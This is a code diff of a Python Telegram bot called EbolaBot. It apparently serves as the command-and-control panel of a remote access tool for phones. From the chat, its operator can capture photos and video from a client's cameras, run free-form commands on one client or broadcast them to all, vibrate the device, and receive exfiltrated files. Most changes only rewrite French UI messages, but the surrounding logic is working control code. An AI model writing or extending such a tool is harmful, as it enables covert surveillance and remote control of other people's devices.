+            try:
+                cam = int(data.split(":", 1)[1])
+                if cam < 0:
+                    raise ValueError
+            except ValueError:
+                await self.answer(query, "Numéro de caméra invalide.", self.kb_photo())
+                return
+            await self.execute_client_command(query, f"takepic {cam}")
+            return
+        if data.startswith("startvid:"):
+            try:
+                cam = int(data.split(":", 1)[1])
+                if cam < 0:
+                    raise ValueError
+            except ValueError:
+                await self.answer(query, "Numéro de caméra invalide.", self.kb_video())
+                return
+            await self.execute_client_command(query, f"startVideo {cam}")
             return
 
         # --- confirmations ---
         if data == "confirm:bye":
             active = self.control.active_session()
             if active is None:
-                await self.answer(query, "Aucun client actif.", self.kb_commands())
+                await self.answer(
+                    query,
+                    "Aucun client sélectionné.\nOuvrez Clients pour choisir un appareil.",
+                    self.kb_sessions())
                 return
-            await self.answer(query,
-                              f"❌ Déconnecter {self.control.describe(active)} ?\n"
-                              "(Le client se reconnectera automatiquement.)",
-                              self.kb_confirm("confirm:bye_yes"))
+            await self.answer(
+                query,
+                f"Déconnecter le client {self.control.describe(active)} ?\n"
+                "Le client se reconnectera automatiquement.",
+                self.kb_confirm("confirm:bye_yes", "menu:cmds",
+                                "Oui, déconnecter", "Annuler"))
             return
         if data == "confirm:bye_yes":
             active = self.control.active_session()
             if active is None:
-                await self.answer(query, "Aucun client actif.", self.kb_commands())
+                await self.answer(query, "Aucun client sélectionné.", self.kb_sessions())
                 return
-            ok, res = self.control.disconnect(active.session_id)
+            self.control.disconnect(active.session_id)
             self.shell_session_id = None
-            await self.answer(query, ("✅ " if ok else "❌ ") + str(res), self.kb_sessions())
+            await self.answer(query, "Client déconnecté.\n\n" + self.sessions_text(),
+                              self.kb_sessions())
             return
         if data == "confirm:srv_stop":
-            await self.answer(query, "⏹️ Arrêter le serveur TCP ?\nLes clients seront déconnectés.",
-                              self.kb_confirm("confirm:srv_stop_yes", "menu:server"))
+            await self.answer(
+                query,
+                "Arrêter le serveur TCP ?\nLes clients seront déconnectés et se "
+                "reconnecteront au redémarrage.",
+                self.kb_confirm("confirm:srv_stop_yes", "menu:server",
+                                "Oui, arrêter", "Annuler"))
             return
         if data == "confirm:srv_stop_yes":
             ok, msg = await asyncio.to_thread(self.control.stop)
             self.shell_session_id = None
-            await self.answer(query, self.server_status_text() + "\n\n" + ("✅ " if ok else "❌ ") + msg,
+            result = "Serveur arrêté." if ok else "Impossible d'arrêter le serveur : " + str(msg)
+            await self.answer(query, self.server_status_text() + "\n\n" + result,
                               self.kb_server())
             return
         if data == "confirm:srv_restart":
-            await self.answer(query, "🔄 Redémarrer le serveur TCP ?\nLes clients seront déconnectés.",
-                              self.kb_confirm("confirm:srv_restart_yes", "menu:server"))
+            await self.answer(
+                query,
+                "Redémarrer le serveur TCP ?\nLes clients seront déconnectés et se "
+                "reconnecteront automatiquement.",
+                self.kb_confirm("confirm:srv_restart_yes", "menu:server",
+                                "Oui, redémarrer", "Annuler"))
             return
         if data == "confirm:srv_restart_yes":
             ok, msg = await asyncio.to_thread(self.control.restart)
             self.shell_session_id = None
-            await self.answer(query, self.server_status_text() + "\n\n" + ("✅ " if ok else "❌ ") + msg,
+            result = "Serveur redémarré." if ok else "Impossible de redémarrer : " + str(msg)
+            await self.answer(query, self.server_status_text() + "\n\n" + result,
                               self.kb_server())
             return
 
         # --- serveur ---
         if data == "srv:start":
             ok, msg = await asyncio.to_thread(self.control.start)
-            await self.answer(query, self.server_status_text() + "\n\n" + ("✅ " if ok else "❌ ") + msg,
+            result = "Serveur démarré." if ok else "Impossible de démarrer : " + str(msg)
+            await self.answer(query, self.server_status_text() + "\n\n" + result,
                               self.kb_server())
             return
 
-        # --- prompts de saisie ---
+        # --- prompts de saisie (message separe, le menu reste ouvert) ---
         if data.startswith("prompt:"):
             action = data.split(":", 1)[1]
             prompts = {
-                "takepic": "📸 Envoie l'identifiant de la caméra (ex: 0 ou 1) :",
-                "startvideo": "🎥 Envoie l'identifiant de la caméra (ex: 0 ou 1) :",
-                "vibrate": "📳 Envoie un nombre de vibrations (1 à 10) :",
-                "raw": "⚙️ Envoie la commande libre à exécuter sur le client actif :",
-                "broadcast": "📢 Envoie la commande à diffuser à tous les clients actifs :",
-                "label_active": "🏷️ Envoie le nom du label pour le client actif :",
-                "unlabel": "🏷️ Envoie le nom du label à supprimer :",
-                "bye_ref": "❌ Envoie la référence du client à déconnecter (#n, label, id) :",
+                "takepic": ("Photo\n\nEnvoyez le numéro de la caméra (exemple : 0).\n"
+                            "Utilisez les boutons Caméra 0/1/2 pour un choix direct, "
+                            "ou Informations > Lister les caméras pour connaître les numéros."),
+                "startvideo": ("Vidéo\n\nEnvoyez le numéro de la caméra pour démarrer "
+                               "l'enregistrement (exemple : 0).\nUtilisez les boutons "
+                               "Caméra 0/1/2 pour un choix direct."),
+                "vibrate": "Vibration\n\nCombien de fois le téléphone doit-il vibrer ?\nEnvoyez un nombre entre 1 et 10.",
+                "raw": "Commande libre\n\nEnvoyez la commande à exécuter sur le client actif.",
+                "broadcast": "Diffusion\n\nEnvoyez la commande à envoyer à tous les clients actifs.",
+                "label_active": ("Nommer le client actif\n\nEnvoyez un nom court "
+                                 "(lettres, chiffres, tiret ou underscore, 32 caractères maximum)."),
+                "unlabel": ("Supprimer un nom\n\nEnvoyez le nom du label à supprimer."),
+                "bye_ref": ("Déconnecter un client\n\nEnvoyez le numéro (#1), le nom "
+                            "ou le début de l'identifiant du client à déconnecter."),
             }
-            extra = None
             if action not in prompts:
                 await self.answer(query, "Action inconnue.", self.kb_main())
                 return
-            self.pending[(query.message.chat_id, query.from_user.id)] = (action, extra)
-            await self.answer(query, prompts[action],
-                              InlineKeyboardMarkup([[InlineKeyboardButton("Annuler", callback_data="cancel")]]))
+            chat_id = query.message.chat_id
+            user_id = query.from_user.id
+            sent = await self.reply(query.message, prompts[action], self.cancel_keyboard())
+            prompt_msg_id = sent.message_id if sent is not None else None
+            self.pending[(chat_id, user_id)] = (action, None, chat_id, prompt_msg_id)
             return
         if data == "cancel":
             self.pending.pop((query.message.chat_id, query.from_user.id), None)
-            await self.answer(query, self.server_status_text(), self.kb_main())
+            await self.answer(query, "Saisie annulée.", None)
             return
         if data == "noop":
             return
@@ -870,7 +1135,7 @@ class EbolaBot:
                 if session is not None and isinstance(session.device_info, dict):
                     model = session.device_info.get("model", "-")
                 await self.send_text_to_targets(
-                    f"🟢 Client connecté : {self.control.describe(session)} ({model})")
+                    f"Client connecté : {self.control.describe(session)} ({model})")
         elif etype == "session_closed":
             session = event.get("session")
             if self.shell_session_id and session is not None \
@@ -878,15 +1143,16 @@ class EbolaBot:
                 self.shell_session_id = None
             if self.config.notify_sessions and session is not None and session.client_id:
                 await self.send_text_to_targets(
-                    f"🔴 Client déconnecté : {self.control.describe(session)}")
+                    f"Client déconnecté : {self.control.describe(session)}")
 
     async def handle_response_event(self, event):
         session = event.get("session")
         action = event.get("action", "")
         text = event.get("text", "")
         tag = self.control.describe(session)
-        header = f"[{tag}] {action}"
-        body = (header + ":\n" + text) if text else header
+        label = ACTION_LABELS.get((action or "").lower(), action)
+        header = f"[{tag}] {label}"
+        body = (header + " :\n" + text) if text else header
         await self.send_text_to_targets(body)
 
     async def handle_file_event(self, event):
@@ -906,14 +1172,17 @@ class EbolaBot:
                 prepare_for_telegram, path, self.config.max_upload_bytes, True)
         except Exception as e:
             LOG.exception("Preparation fichier %s impossible", path)
-            await self.send_text_to_targets(f"[{tag}] ❌ Impossible de préparer {kind} ({e})")
+            kind_label = KIND_LABELS.get((kind or "").lower(), kind)
+            await self.send_text_to_targets(
+                f"[{tag}] Impossible de préparer {kind_label} : {e}")
             return
         try:
             parts = plan["parts"]
             total = plan["total_parts"]
             playable = plan["playable"]
             original_name = Path(plan["original"]).name
-            base = f"[{tag}] {kind} — {format_size(size)} ({original_name})"
+            kind_label = KIND_LABELS.get((kind or "").lower(), kind)
+            base = f"[{tag}] {kind_label} - {format_size(size)} ({original_name})"
             hint = ""
             if plan["split"] and not playable:
                 hint = reassembly_hint(parts, original_name)
@@ -996,7 +1265,7 @@ class EbolaBot:
             LOG.warning("Envoi fichier %s vers chat %s echoue: %s", p.name, chat_id, e)
             try:
                 await bot.send_message(chat_id=chat_id,
-                                       text=f"❌ Envoi de {p.name} impossible: {e}")
+                                       text=f"Envoi de {p.name} impossible : {e}")
             except Exception:
                 pass
 
